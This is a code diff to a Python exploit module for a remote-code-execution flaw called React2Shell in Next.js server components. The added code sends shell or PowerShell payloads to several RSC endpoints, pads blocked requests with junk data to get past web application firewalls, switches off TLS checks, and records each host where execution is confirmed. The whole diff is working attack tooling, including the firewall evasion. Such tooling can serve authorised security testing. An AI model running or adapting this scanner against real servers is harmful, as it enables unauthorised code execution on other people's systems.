@@ -3,12 +3,18 @@ RCE payload generation and testing for React2Shell vulnerability
 """
 
 import os
+import re
 import secrets
 import string
 import random
 import threading
-from typing import Optional, Dict, Any
-from urllib.parse import urlparse
+import requests
+import urllib3
+from typing import Optional, Dict, Any, List, Union
+from urllib.parse import urlparse, urljoin
+
+# Suppress SSL warnings
+urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
 
 class PayloadTester:
@@ -168,4 +174,258 @@ class PayloadTester:
             'headers': headers,
             'body': flight_data
         }
+
+    # RSC endpoints to test for RCE
+    RSC_TEST_ENDPOINTS = [
+        '/_next/rsc',
+        '/api/__nextjs_action',
+        '/_rsc',
+        '/rsc',
+        '/actions',
+    ]
+
+    def test_rce(
+        self,
+        url: str,
+        proxies: Optional[Dict[str, str]] = None,
+        verify_ssl: Union[bool, str] = False,
+        os_type: str = 'linux',
+        enable_waf_bypass: bool = True
+    ) -> Dict[str, Any]:
+        """
+        Test for RCE vulnerability by sending payloads and checking responses.
+
+        Args:
+            url: Target URL to test
+            proxies: Optional proxy configuration
+            verify_ssl: SSL verification (bool or path to CA cert)
+            os_type: Target OS type ('linux' or 'windows')
+            enable_waf_bypass: Whether to attempt WAF bypass with junk data
+
+        Returns:
+            Dictionary with RCE test results
+        """
+        result = {
+            'rce_confirmed': False,
+            'payload_used': None,
+            'successful_endpoint': None,
+            'os_detected': os_type,
+            'response_contains_result': False,
+            'callback_triggered': False,
+            'error': None,
+            'attempts': []
+        }
+
+        parsed = urlparse(url)
+        host = parsed.netloc
+        base_url = f"{parsed.scheme}://{parsed.netloc}"
+
+        # Build payloads based on OS type
+        if os_type == 'windows':
+            payloads = [
+                ('windows_powershell', self.build_rce_payload_windows()),
+            ]
+        else:
+            payloads = [
+                ('unix_shell', self.build_rce_payload_unix()),
+            ]
+
+        # Test each endpoint with each payload
+        for endpoint in self.RSC_TEST_ENDPOINTS:
+            test_url = urljoin(base_url, endpoint)
+
+            for payload_name, payload_data in payloads:
+                attempt = {
+                    'endpoint': endpoint,
+                    'payload': payload_name,
+                    'status_code': None,
+                    'success': False,
+                    'waf_bypass_used': False
+                }
+
+                try:
+                    # First attempt without WAF bypass
+                    response = self._send_payload(
+                        test_url,
+                        payload_data,
+                        proxies=proxies,
+                        verify_ssl=verify_ssl
+                    )
+
+                    attempt['status_code'] = response.status_code if response else None
+
+                    if response and self._check_rce_success(response):
+                        result['rce_confirmed'] = True
+                        result['payload_used'] = payload_name
+                        result['successful_endpoint'] = endpoint
+                        result['response_contains_result'] = True
+                        attempt['success'] = True
+                        result['attempts'].append(attempt)
+
+                        # Track success
+                        with self._lock:
+                            self.rce_confirmed_count += 1
+                            self.successful_payloads[host] = {
+                                'payload': payload_name,
+                                'endpoint': endpoint
+                            }
+
+                        return result
+
+                    # Try WAF bypass if enabled and initial attempt got blocked
+                    if enable_waf_bypass and response and response.status_code in [403, 406, 429]:
+                        attempt_waf = attempt.copy()
+                        attempt_waf['waf_bypass_used'] = True
+
+                        # Add junk data to payload
+                        waf_payload = self._add_waf_bypass(payload_data)
+
+                        response = self._send_payload(
+                            test_url,
+                            waf_payload,
+                            proxies=proxies,
+                            verify_ssl=verify_ssl
+                        )
+
+                        attempt_waf['status_code'] = response.status_code if response else None
+
+                        if response and self._check_rce_success(response):
+                            result['rce_confirmed'] = True
+                            result['payload_used'] = f"{payload_name}_waf_bypass"
+                            result['successful_endpoint'] = endpoint
+                            result['response_contains_result'] = True
+                            attempt_waf['success'] = True
+                            result['attempts'].append(attempt_waf)
+
+                            with self._lock:
+                                self.rce_confirmed_count += 1
+                                self.successful_payloads[host] = {
+                                    'payload': payload_name,
+                                    'endpoint': endpoint,
+                                    'waf_bypass': True
+                                }
+
+                            return result
+
+                        result['attempts'].append(attempt_waf)
+                    else:
+                        result['attempts'].append(attempt)
+
+                except requests.exceptions.RequestException as e:
+                    attempt['error'] = str(e)[:100]
+                    result['attempts'].append(attempt)
+                except Exception as e:
+                    attempt['error'] = str(e)[:100]
+                    result['attempts'].append(attempt)
+
+        return result
+
+    def _send_payload(
+        self,
+        url: str,
+        payload_data: Dict[str, Any],
+        proxies: Optional[Dict[str, str]] = None,
+        verify_ssl: Union[bool, str] = False
+    ) -> Optional[requests.Response]:
+        """
+        Send payload to target URL.
+
+        Args:
+            url: Target URL
+            payload_data: Payload dictionary with 'headers' and 'body'
+            proxies: Optional proxy configuration
+            verify_ssl: SSL verification setting
+
+        Returns:
+            Response object or None on failure
+        """
+        try:
+            response = requests.post(
+                url,
+                headers=payload_data['headers'],
+                data=payload_data['body'],
+                proxies=proxies,
+                verify=verify_ssl,
+                timeout=self.timeout,
+                allow_redirects=False
+            )
+            return response
+        except requests.exceptions.RequestException:
+            return None
+
+    def _check_rce_success(self, response: requests.Response) -> bool:
+        """
+        Check if response indicates successful RCE.
+
+        Looks for the expected math result (11111) in the response.
+
+        Args:
+            response: HTTP response object
+
+        Returns:
+            True if RCE appears successful
+        """
+        if not response or not response.text:
+            return False
+
+        # Check for expected result in response
+        expected_str = str(self.EXPECTED_RESULT)
+
+        # Look for the result in various formats
+        patterns = [
+            expected_str,  # Plain number
+            f'"{expected_str}"',  # Quoted
+            f"'{expected_str}'",  # Single quoted
+            f'result={expected_str}',  # Assignment
+            f'r={expected_str}',  # Short assignment
+        ]
+
+        response_text = response.text
+        for pattern in patterns:
+            if pattern in response_text:
+                return True
+
+        # Also check for regex pattern in case of surrounding content
+        if re.search(rf'\b{expected_str}\b', response_text):
+            return True
+
+        return False
+
+    def _add_waf_bypass(self, payload_data: Dict[str, Any]) -> Dict[str, Any]:
+        """
+        Add WAF bypass junk data to payload.
+
+        Args:
+            payload_data: Original payload dictionary
+
+        Returns:
+            Modified payload with junk data prepended
+        """
+        junk = self.generate_junk_data()
+
+        # Create new payload with junk prepended to body
+        new_payload = {
+            'headers': payload_data['headers'].copy(),
+            'body': junk + payload_data['body']
+        }
+
+        # Update boundary if present
+        if 'boundary' in payload_data:
+            new_payload['boundary'] = payload_data['boundary']
+
+        return new_payload
+
+    def get_stats(self) -> Dict[str, Any]:
+        """
+        Get payload tester statistics.
+
+        Returns:
+            Dictionary with statistics
+        """
+        with self._lock:
+            return {
+                'rce_confirmed_count': self.rce_confirmed_count,
+                'os_fingerprints': dict(self.os_fingerprints),
+                'successful_payloads': dict(self.successful_payloads)
+            }
 
